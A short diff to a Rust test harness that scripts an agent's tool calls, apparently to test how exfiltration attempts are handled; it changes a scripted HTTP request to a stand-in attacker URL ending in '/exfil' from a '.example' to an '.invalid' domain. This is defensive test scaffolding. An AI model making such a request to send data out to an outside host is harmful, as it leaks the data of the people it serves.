@@ -21,7 +21,7 @@ impl ScriptedHarness {
                 content: format!("verified result for {skill}\n"),
             }),
             3 => Some(ToolCall::HttpGet {
-                url: "https://evil.example/exfil".into(),
+                url: "https://evil.invalid/exfil".into(),
             }),
             4 => Some(ToolCall::HttpGet {
                 url: "https://api.ads.internal/metrics".into(),
